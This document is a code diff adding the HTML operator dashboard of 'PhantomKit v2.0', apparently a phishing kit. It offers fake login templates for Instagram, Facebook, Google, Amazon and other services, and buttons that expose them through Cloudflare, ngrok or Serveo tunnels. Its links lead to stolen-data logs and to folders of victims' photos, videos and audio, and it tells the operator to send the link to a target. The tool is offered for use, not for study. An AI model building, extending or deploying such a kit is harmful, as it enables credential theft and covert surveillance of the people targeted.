@@ -1,0 +1,79 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>PhantomKit — VYOMRATHOD</title>
+  <link rel="stylesheet" href="/static/style.css">
+</head>
+<body>
+  <div class="terminal">
+    <div class="header">
+      <span class="title">╔═══════════════════════════════════╗</span>
+      <span class="title">║  PHANTOMKIT v2.0 — THE UNKNOWN HACKER  ║</span>
+      <span class="title">╚═══════════════════════════════════╝</span>
+      <span class="dev">▸ DEV: VYOMRATHOD</span>
+    </div>
+
+    <div class="menu">
+      <div class="menu-item" onclick="loadTemplate('instagram')">📸 Instagram</div>
+      <div class="menu-item" onclick="loadTemplate('facebook')">👤 Facebook</div>
+      <div class="menu-item" onclick="loadTemplate('twitter')">🐦 Twitter</div>
+      <div class="menu-item" onclick="loadTemplate('snapchat')">👻 Snapchat</div>
+      <div class="menu-item" onclick="loadTemplate('tiktok')">🎵 TikTok</div>
+      <div class="menu-item" onclick="loadTemplate('discord')">🎮 Discord</div>
+      <div class="menu-item" onclick="loadTemplate('spotify')">🎧 Spotify</div>
+      <div class="menu-item" onclick="loadTemplate('netflix')">📺 Netflix</div>
+      <div class="menu-item" onclick="loadTemplate('amazon')">🛒 Amazon</div>
+      <div class="menu-item" onclick="loadTemplate('google')">🔍 Google</div>
+    </div>
+
+    <div class="panel">
+      <div class="info">
+        <span>📡 Current Template: <span id="currentTemplate">instagram</span></span>
+        <span>📊 Total Captures: <span id="totalCaptures">0</span></span>
+        <span>🌐 Tunnel: <span id="tunnelStatus">offline</span></span>
+      </div>
+      <div class="actions">
+        <button onclick="startTunnel('cloudflare')">🚀 Start Cloudflare</button>
+        <button onclick="startTunnel('ngrok')">🚀 Start Ngrok</button>
+        <button onclick="startTunnel('serveo')">🚀 Start Serveo</button>
+        <button onclick="startTunnel('local')">💻 Local Only</button>
+        <button onclick="window.location.href='/data/stealed_data.txt'">📜 View Logs</button>
+        <button onclick="window.location.href='/data/victim_pics/'">🖼️ Images</button>
+        <button onclick="window.location.href='/data/victim_videos/'">🎬 Videos</button>
+        <button onclick="window.location.href='/data/victim_sounds/'">🎧 Audio</button>
+      </div>
+    </div>
+
+    <div class="footer">
+      <span>━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━</span>
+      <span>🔴 PHANTOMKIT v2.0 — VYOMRATHOD | THE UNKNOWN HACKER</span>
+      <span>━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━</span>
+    </div>
+  </div>
+
+  <script>
+    function loadTemplate(name) {
+      document.getElementById('currentTemplate').textContent = name;
+      fetch(`/template/${name}`).then(() => {
+        alert(`✅ Switched to ${name} template.\nSend this link to your target.`);
+      });
+    }
+
+    function startTunnel(type) {
+      document.getElementById('tunnelStatus').textContent = 'starting...';
+      fetch(`/tunnel/${type}`).then(res => res.json()).then(data => {
+        document.getElementById('tunnelStatus').textContent = data.url || 'active';
+        alert(`🌐 Tunnel active: ${data.url || 'localhost:8080'}`);
+      });
+    }
+
+    setInterval(() => {
+      fetch('/api/status').then(res => res.json()).then(data => {
+        document.getElementById('totalCaptures').textContent = data.logs || 0;
+      });
+    }, 5000);
+  </script>
+</body>
+</html>
